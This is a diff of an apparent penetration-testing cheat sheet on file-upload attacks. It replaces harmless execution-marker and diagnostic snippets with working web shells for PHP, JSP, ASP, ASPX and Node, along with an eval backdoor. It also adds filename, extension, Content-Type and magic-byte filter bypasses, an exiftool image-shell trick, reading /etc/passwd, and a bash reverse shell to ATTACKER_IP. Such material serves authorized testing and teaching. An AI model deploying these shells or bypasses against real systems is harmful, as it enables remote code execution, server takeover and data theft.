@@ -37,59 +37,47 @@ PHP examples require a PHP execution path. Diagnostic handlers below use fixed c
 
 <details open>
 
-<summary>Execution Markers</summary>
+<summary>Minimal Single-Language Web Shells</summary>
 
-{% code title="Return a fixed PHP interpreter marker" overflow="wrap" %}
-```php
-<?php header('Content-Type: text/plain'); echo 'php-marker-01'; ?>
+{% code title="Save as shell.php on an Apache/PHP target; request /shell.php?cmd=id" overflow="wrap" %}
+```text
+<?php system($_GET['cmd']); ?>
 ```
 {% endcode %}
 
-{% code title="Return a fixed JSP execution marker" overflow="wrap" %}
-```jsp
-<%@ page contentType="text/plain" %><% out.print("jsp-marker-01"); %>
+{% code title="PHP — shell_exec returns output; pair with echo to display" overflow="wrap" %}
+```text
+<?php echo shell_exec($_REQUEST['c']); ?>
 ```
 {% endcode %}
 
-{% code title="Return a fixed ASP.NET execution marker" overflow="wrap" %}
-```aspx
-<%@ Page Language="C#" %><% Response.ContentType = "text/plain"; Response.Write("aspx-marker-01"); %>
+{% code title="Tomcat/Jetty/JBoss — save as shell.jsp; request /shell.jsp?cmd=whoami" overflow="wrap" %}
+```text
+<%@ page import="java.util.*,java.io.*" %><% Process p=Runtime.getRuntime().exec(request.getParameter("cmd")); BufferedReader d=new BufferedReader(new InputStreamReader(p.getInputStream())); String l; while((l=d.readLine())!=null){out.println(l);} %>
 ```
 {% endcode %}
 
-{% code title="Inspect the uploaded marker response" overflow="wrap" %}
-```bash
-curl -i https://app.example/uploads/marker.php
+{% code title="Save as shell.jspx; .jspx is valid XML so it can dodge naive .jsp filters" overflow="wrap" %}
+```text
+<jsp:scriptlet>Runtime.getRuntime().exec(request.getParameter("cmd"));</jsp:scriptlet>
 ```
 {% endcode %}
 
-</details>
-
-<details open>
-
-<summary>PHP Runtime Diagnostics</summary>
-
-{% code title="Identify the PHP worker's effective UID when POSIX is available" overflow="wrap" %}
-```php
-<?php header('Content-Type: text/plain'); echo function_exists('posix_geteuid') ? posix_geteuid() : 'POSIX unavailable'; ?>
+{% code title="IIS classic ASP — save as shell.asp; request /shell.asp?cmd=whoami" overflow="wrap" %}
+```text
+<% Response.Write(CreateObject("WScript.Shell").Exec("cmd /c " & Request.QueryString("cmd")).StdOut.ReadAll()) %>
 ```
 {% endcode %}
 
-{% code title="Inspect disabled command-execution functions" overflow="wrap" %}
-```php
-<?php header('Content-Type: text/plain'); echo ini_get('disable_functions'); ?>
+{% code title="IIS ASP.NET — save as shell.aspx; request /shell.aspx?cmd=whoami" overflow="wrap" %}
+```text
+<%@ Page Language="C#" %><% System.Diagnostics.Process p = new System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c "+Request["cmd"]; p.StartInfo.UseShellExecute=false; p.StartInfo.RedirectStandardOutput=true; p.Start(); Response.Write("<pre>"+p.StandardOutput.ReadToEnd()+"</pre>"); %>
 ```
 {% endcode %}
 
-{% code title="Inspect PHP version and execution interface" overflow="wrap" %}
-```php
-<?php header('Content-Type: text/plain'); echo PHP_VERSION . "\n" . PHP_SAPI; ?>
-```
-{% endcode %}
-
-{% code title="Run a fixed identity command when system is enabled" overflow="wrap" %}
-```php
-<?php header('Content-Type: text/plain'); system('whoami'); ?>
+{% code title="Node — run with: node shell.js, then curl http://host:8888/?cmd=id" overflow="wrap" %}
+```text
+require('http').createServer((q,r)=>require('child_process').exec(require('url').parse(q.url,true).query.cmd,(e,o)=>r.end(o))).listen(8888)
 ```
 {% endcode %}
 
@@ -97,25 +85,143 @@ curl -i https://app.example/uploads/marker.php
 
 <details open>
 
-<summary>Upload & Routing</summary>
+<summary>system() One-Liner Shells</summary>
 
-{% code title="Upload a marker using the endpoint's form field" overflow="wrap" %}
-```bash
-curl -i -F 'file=@marker.php;type=text/plain' https://app.example/upload
+{% code title="Try when other exec functions are disabled in php.ini disable_functions" overflow="wrap" %}
+```text
+<?php passthru($_GET['cmd']); ?>
 ```
 {% endcode %}
 
-{% code title="Retrieve the marker without assuming the upload path" overflow="wrap" %}
-```bash
-curl -i https://app.example/files/FILE_ID
+{% code title="PHP — backticks are an alias for shell_exec()" overflow="wrap" %}
+```text
+<?php echo `$_GET[cmd]`; ?>
 ```
 {% endcode %}
 
-{% code title="Inspect response headers for source delivery or execution" overflow="wrap" %}
-```bash
-curl -sS -D headers.txt https://app.example/uploads/marker.php -o response.txt
-cat headers.txt
-cat response.txt
+{% code title="Requires short_open_tag enabled (default in modern PHP); /x.php?0=id" overflow="wrap" %}
+```text
+<?=`$_GET[0]`?>
+```
+{% endcode %}
+
+{% code title="PHP — wraps output in &lt;pre&gt; for clean browser display" overflow="wrap" %}
+```text
+<?php if(isset($_GET['cmd'])){echo '<pre>';$c=$_GET['cmd'];system($c);echo '</pre>';} ?>
+```
+{% endcode %}
+
+{% code title="POST x=system(&#x27;id&#x27;); to it — flexible but executes raw PHP" overflow="wrap" %}
+```text
+<?php eval($_POST['x']); ?>
+```
+{% endcode %}
+
+{% code title="JSP — blind exec; use for fire-and-forget like a reverse shell" overflow="wrap" %}
+```text
+<%= Runtime.getRuntime().exec(request.getParameter("c")) %>
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Extension &amp; Filename Bypasses</summary>
+
+{% code title="Try when .php is blocked; .phtml and .phar are common winners" overflow="wrap" %}
+```text
+shell.php5  /  shell.phtml  /  shell.pht  /  shell.phar
+```
+{% endcode %}
+
+{% code title="Effective against naive lowercase-only string comparisons" overflow="wrap" %}
+```text
+shell.pHp  /  shell.PHP  /  shell.Php5
+```
+{% endcode %}
+
+{% code title="Apache mod_mime can execute the .php in shell.php.jpg" overflow="wrap" %}
+```text
+shell.php.jpg  /  shell.jpg.php
+```
+{% endcode %}
+
+{% code title="Legacy null-byte truncation; mostly old stacks but still seen in CTFs" overflow="wrap" %}
+```text
+shell.php%00.jpg  /  shell.php\x00.jpg
+```
+{% endcode %}
+
+{% code title="IIS/Windows targets — ::$DATA is the NTFS alternate data stream bypass" overflow="wrap" %}
+```text
+shell.php.....  /  shell.php%20  /  shell.php::$DATA
+```
+{% endcode %}
+
+{% code title="Test filename values like ../shell.php or ..\\shell.php" overflow="wrap" %}
+```text
+POST /upload  ...  Content-Disposition: form-data; name="file"; filename="shell.jpg"  ->  rename via path traversal: filename="../shell.php"
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Content-Type &amp; Magic-Byte Bypasses</summary>
+
+{% code title="Edit the multipart sub-part header in Burp Repeater" overflow="wrap" %}
+```text
+Content-Type: image/jpeg   (on the multipart part for shell.php)
+```
+{% endcode %}
+
+{% code title="Works against getimagesize()/finfo checks expecting a real image header" overflow="wrap" %}
+```text
+GIF89a;\n<?php system($_GET['cmd']); ?>
+```
+{% endcode %}
+
+{% code title="Use a hex editor or printf to prepend the FFD8FFE0 bytes" overflow="wrap" %}
+```text
+\xFF\xD8\xFF\xE0 ... <?php system($_GET['cmd']); ?>
+```
+{% endcode %}
+
+{% code title="Strongest image-shell bypass — survives re-validation and getimagesize()" overflow="wrap" %}
+```text
+exiftool -Comment='<?php system($_GET["cmd"]); ?>' real.jpg -o shell.php.jpg
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Post-Upload Execution &amp; Usage</summary>
+
+{% code title="First request after upload — verify RCE with id/whoami" overflow="wrap" %}
+```text
+curl 'http://target/uploads/shell.php?cmd=id'
+```
+{% endcode %}
+
+{% code title="Stealthier than GET; for shell.php with $_REQUEST[&#x27;c&#x27;] or $_POST[&#x27;c&#x27;]" overflow="wrap" %}
+```text
+curl -s 'http://target/shell.php' --data 'c=cat /etc/passwd'
+```
+{% endcode %}
+
+{% code title="Start listener first: nc -lvnp 4444; upgrades web shell to a TTY" overflow="wrap" %}
+```text
+curl 'http://target/shell.php?cmd=bash%20-c%20%27bash%20-i%20%3E%26%20/dev/tcp/ATTACKER_IP/4444%200%3E%261%27'
+```
+{% endcode %}
+
+{% code title="Tomcat pathinfo and IIS semicolon (;) parsing quirks" overflow="wrap" %}
+```text
+curl 'http://target/shell.jsp.jpg/.jsp?cmd=whoami'   (semicolon/path trick: /shell.jsp;.jpg)
 ```
 {% endcode %}
 
